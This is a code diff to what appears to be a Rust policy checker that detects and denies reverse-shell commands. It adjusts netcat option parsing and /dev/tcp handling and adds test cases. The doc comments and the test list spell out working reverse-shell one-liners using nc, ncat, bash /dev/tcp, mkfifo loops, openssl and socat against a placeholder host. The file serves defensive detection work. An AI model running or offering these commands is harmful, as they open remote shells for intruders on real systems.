@@ -70,37 +70,29 @@ fn connects_a_shell(bash: &Bash) -> bool {
 }
 
 /// `nc h 80 -e /bin/sh`, `ncat --sh-exec 'bash -i' h 80`. `-c` and `-e` mean
-/// other things in some versions (TLS, CRLF), so the value must be a shell.
+/// other things in some versions (TLS, CRLF), so a shell must
+/// be named as well.
 fn netcat_runs_shell(argv: &Argv) -> bool {
     if !NETCATS.contains(&argv.head_basename()) {
         return false;
     }
-    let mut words = argv.args.iter().map(String::as_str);
-    while let Some(arg) = words.next() {
-        let attached = if let Some(long) = arg.strip_prefix("--") {
+    let mut runs_program = false;
+    let mut shell = false;
+    for arg in &argv.args {
+        let value = if let Some(long) = arg.strip_prefix("--") {
             let (name, value) = long.split_once('=').unwrap_or((long, ""));
-            if !matches!(name, "exec" | "sh-exec") {
-                continue;
-            }
+            runs_program |= matches!(name, "exec" | "sh-exec");
             value
-        } else if let Some((_, value)) = arg
-            .strip_prefix('-')
-            .and_then(|cluster| cluster.split_once(['e', 'c']))
-        {
-            value
+        } else if let Some(cluster) = arg.strip_prefix('-') {
+            let option = cluster.find(['e', 'c']);
+            runs_program |= option.is_some();
+            option.map_or("", |at| &cluster[at + 1..])
         } else {
-            continue;
+            arg
         };
-        let value = if attached.is_empty() {
-            words.next().unwrap_or_default()
-        } else {
-            attached
-        };
-        if names_shell(value) {
-            return true;
-        }
+        shell |= names_shell(value);
     }
-    false
+    runs_program && shell
 }
 
 /// `socat TCP:h:80 EXEC:'bash -li',pty`
@@ -137,10 +129,13 @@ fn names_shell(text: &str) -> bool {
 /// `bash < /dev/tcp/h/80`, `exec 3<>/dev/tcp/h/80; sh <&3`.
 fn shell_uses_socket(bash: &Bash) -> bool {
     let is_socket = |pipe: &Pipeline| pipe.redirects.iter().any(|r| is_dev_tcp_or_udp(&r.target));
-    let socket_descriptor = bash
-        .segments
-        .iter()
-        .any(|pipe| is_socket(pipe) && pipe.commands.iter().any(|c| c.head_basename() == "exec"));
+    let socket_descriptor = bash.segments.iter().any(|pipe| {
+        is_socket(pipe)
+            && pipe
+                .commands
+                .iter()
+                .any(|c| unwrap_all_prefix_wrappers(c).head_basename() == "exec")
+    });
     bash.segments.iter().any(|pipe| {
         let wired = is_socket(pipe)
             || (socket_descriptor
@@ -171,7 +166,8 @@ fn loops_through_connector(pipe: &Pipeline) -> bool {
         && pipe
             .redirects
             .iter()
-            .filter(|r| r.op == RedirectOp::Stdout && !is_descriptor(&r.target))
+            .filter(|r| matches!(r.op, RedirectOp::Stdout | RedirectOp::StdoutAppend))
+            .filter(|r| !is_descriptor(&r.target))
             .any(|out| {
                 pipe.commands
                     .iter()
@@ -204,7 +200,9 @@ mod tests {
         for cmd in [
             "nc h 80 -e /bin/sh",
             "nc -e /bin/sh h 80",
-            "nc -lvpe 4444 /bin/sh -e bash",
+            "nc -lvpe 4444 /bin/sh",
+            "nc -c -e /bin/sh h 80",
+            "nc -lce /bin/sh",
             "nc -e/bin/bash h 80",
             "ncat h 80 -c 'bash -i'",
             "ncat --exec=/bin/bash h 80",
@@ -219,8 +217,10 @@ mod tests {
             "bash < /dev/tcp/h/80",
             "python3 < /dev/tcp/h/80",
             "exec 3<>/dev/tcp/h/80; sh <&3 >&3 2>&3",
+            "command exec 3<>/dev/tcp/h/80; sh <&3",
             "bash -c 'bash -i >& /dev/tcp/h/80 0>&1'",
             "mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc h 80 > /tmp/f",
+            "sh < f | nc h 80 >> f",
             "sh -i < f 2>&1 | openssl s_client -quiet -connect h:80 > f",
         ] {
             assert!(matches!(eval(cmd), Some(Decision::Deny { .. })), "{cmd}");
